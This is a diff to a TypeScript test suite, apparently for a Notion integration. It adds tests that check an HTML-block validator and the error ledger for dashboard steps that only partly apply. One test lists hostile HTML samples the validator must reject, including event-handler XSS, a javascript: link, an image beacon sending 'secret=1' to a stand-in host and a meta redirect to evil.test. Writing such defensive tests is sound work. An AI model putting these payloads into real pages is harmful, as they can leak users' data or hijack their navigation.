@@ -68,6 +68,24 @@ describe("P0 interactive HTML blocks lifecycle", () => {
     );
   });
 
+  it("rejects active embeds, event handlers, exfiltration URLs, browser storage, and remote assets", async () => {
+    const cases: Array<[string, string]> = [
+      ['<iframe srcdoc="<script>top.location=1</script>"></iframe>', "active_embedded_content"],
+      ['<svg onload="alert(1)"></svg>', "inline_event_handler"],
+      ['<a href="javascript:alert(1)">click</a>', "dangerous_url_scheme"],
+      ['<img src="https://example.test/collect?secret=1">', "external_media_resource"],
+      ['<style>@import "https://example.test/track.css";</style>', "external_css_resource"],
+      ['<script>window.parent.postMessage("data", "*");</script>', "form_or_navigation"],
+      ['<script>localStorage.setItem("x", "secret")</script>', "form_or_navigation"],
+      ['<meta http-equiv="refresh" content="0;url=https://evil.test">', "form_or_navigation"],
+    ];
+    for (const [html, expectedCode] of cases) {
+      const result = await dispatch("validate_html_block", { component_id: "adversarial", html });
+      expect(result).toMatchObject({ ok: true, data: { valid: false } });
+      expect((result as any).data.issues.map((issue: { code: string }) => issue.code)).toContain(expectedCode);
+    }
+  });
+
   it("creates, reads, lists, updates, ensures idempotently, and refreshes interactive HTML embed blocks", async () => {
     notionStub.blocks.retrieve.mockResolvedValue({
       id: "blk-embed-1",
@@ -245,6 +263,62 @@ describe("P1 visual component registry, dashboard compiler, relations, and visua
 
     const exported = await dispatch("export_dashboard_layout", { page_id: PAGE });
     expect(exported).toMatchObject({ ok: true, data: { snapshot_version: "1.0" } });
+  });
+
+  it("fails closed with a structured reconciliation ledger when dashboard steps partially apply", async () => {
+    notionStub.blocks.children.append
+      .mockResolvedValueOnce({ results: [{ id: "banner-created", type: "callout" }] })
+      .mockRejectedValueOnce(new Error("synthetic tab append failure"));
+    const result = await dispatch("apply_dashboard_manifest", {
+      manifest: {
+        dashboard_id: "partial-fixture",
+        title: "Synthetic Partial Application",
+        target_page_id: PAGE,
+        banner_callout: { text: "STAGING" },
+        tabs: [{ label: "Overview" }],
+        visuals: [],
+        native_views: [],
+      },
+    });
+    expect(result).toMatchObject({
+      ok: false,
+      error: {
+        code: "dashboard_partial_failure",
+        details: {
+          non_atomic: true,
+          reconciliation_required: true,
+          completed_count: 1,
+          failed_count: 1,
+          effects: [
+            { step: "callout", id: "banner", status: "completed" },
+            { step: "tabs", id: "tab_container", status: "failed" },
+          ],
+        },
+      },
+    });
+    expect(notionStub.blocks.children.append).toHaveBeenCalledTimes(2);
+  });
+
+  it("preserves failure-before-success ordering in the non-atomic effect ledger", async () => {
+    notionStub.blocks.children.append.mockRejectedValueOnce(new Error("synthetic banner timeout"));
+    const result = await dispatch("apply_dashboard_manifest", {
+      manifest: {
+        dashboard_id: "ordered-fixture",
+        title: "Synthetic Ordered Effects",
+        target_page_id: PAGE,
+        banner_callout: { text: "STAGING" },
+        tabs: [{ label: "Overview" }],
+        visuals: [],
+        native_views: [],
+      },
+    });
+    expect(result).toMatchObject({ ok: false, error: {
+      code: "dashboard_partial_failure",
+      details: { effects: [
+        { step: "callout", status: "failed" },
+        { step: "tabs", status: "completed" },
+      ] },
+    } });
   });
 
   it("inspects dual_property relations, paginates >25 relations, builds graphs, and distinguishes inaccessible vs empty", async () => {
